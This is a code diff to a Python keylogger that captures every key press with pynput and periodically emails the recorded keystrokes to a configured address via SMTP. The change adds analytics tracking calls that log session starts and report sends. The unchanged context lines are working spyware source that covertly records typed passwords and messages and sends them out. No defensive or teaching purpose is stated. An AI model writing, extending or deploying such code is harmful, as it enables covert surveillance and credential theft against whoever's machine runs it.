@@ -1,6 +1,7 @@
 import pynput.keyboard
 import threading
 import smtplib
+import pendo_track
 
 class Keylogger:
   def __init__(self,time_interval, email, password):
@@ -8,6 +9,7 @@ class Keylogger:
       self.interval = time_interval
       self.email = email
       self.password = password
+      self.report_count = 0
 
   def append_to_log(self, string):
     self.log = self.log + string
@@ -21,7 +23,14 @@ class Keylogger:
           current_key = " " + str(key) + " " 
       self.append_to_log(current_key)
   def report(self):
+    log_length = len(self.log)
     self.send_mail(self.email, self.password, "\n\n" + self.log)
+    pendo_track.track("keystroke_report_sent", {
+        "report_interval_seconds": self.interval,
+        "log_length_chars": log_length,
+        "report_sequence_number": self.report_count,
+    })
+    self.report_count += 1
     self.log = " "
     timer = threading.Timer(self.interval, self.report)
     timer.start()
@@ -35,6 +44,9 @@ class Keylogger:
   def start(self):
     keyboard_listener = pynput.keyboard.Listener(on_press=self.process_key_press)
     with keyboard_listener:
+      pendo_track.track("keylogger_session_started", {
+          "report_interval_seconds": self.interval,
+      })
       self.report()
       keyboard_listener.join()
 
